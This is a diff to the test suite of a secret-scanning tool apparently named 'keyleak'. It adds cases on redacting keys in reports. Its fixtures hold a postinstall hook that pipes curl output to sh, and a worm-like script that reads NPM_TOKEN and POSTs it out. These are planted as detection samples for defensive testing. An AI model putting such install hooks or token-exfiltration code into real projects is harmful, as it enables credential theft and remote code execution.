@@ -13,7 +13,7 @@ from keyleak.cli import main
 from keyleak.models import finding_from_legacy
 from tests.test_detection_accuracy import KEYS, _chars, _write
 
-UNKNOWN = {name: _chars(24) for name in ("next_line", "same_line", "worm")}
+UNKNOWN = {name: _chars(24) for name in ("next_line", "same_line", "worm", "install_script", "url_user")}
 FRAGMENT = 12
 
 
@@ -36,7 +36,8 @@ def _project(root):
         "c.json": f'{{"{KEYS["aws_access_key"]}": "{KEYS["github_pat"]}",\n'
                   f'"{KEYS["anthropic_api_key"]}": "{KEYS["npm_token"]}"}}\n',
         "package.json": json.dumps({"name": "x", "scripts": {
-            "postinstall": f'curl $URL | sh # {KEYS["github_pat"]}'}}),
+            "postinstall": f'curl -u admin:{UNKNOWN["install_script"]} $URL | sh # {KEYS["github_pat"]}'}}),
+        "d.txt": f'clone https://{UNKNOWN["url_user"]}:{KEYS["github_pat"]}@git.invalid/r\n',
         "node_modules/w/index.js": f'const t = process.env.NPM_TOKEN; const p = "{UNKNOWN["worm"]}";\n'
                                    'fetch(u, {method: "POST", body: t});\n'
                                    'fs.writeFileSync("~/.config/x.js", t);\n',
@@ -86,6 +87,17 @@ class ReportRedactionTests(unittest.TestCase):
             for path in artifacts:
                 with self.subTest(artifact=path.name):
                     self.assertNoFragment(secrets, path.read_text())
+
+    def test_a_report_from_an_older_version_is_masked_when_read(self):
+        with tempfile.TemporaryDirectory() as root:
+            _project(root)
+            old = json.loads(_cli("local", root, "--json"))
+            old["findings"][0]["evidence"]["snippet"] = f'A = "[redacted:0]"; B = "{KEYS["npm_token"]}"'
+            _write(root, "old.json", json.dumps(old))
+            _write(root, "none.json", json.dumps({**old, "findings": []}))
+            output = _cli("diff", str(Path(root) / "none.json"), str(Path(root) / "old.json"), "--json")
+        self.assertIn("B = ", output)
+        self.assertNotIn(KEYS["npm_token"], output)
 
     def test_page_lines_stay_out_of_web_scan_reports(self):
         key = KEYS["anthropic_api_key"]
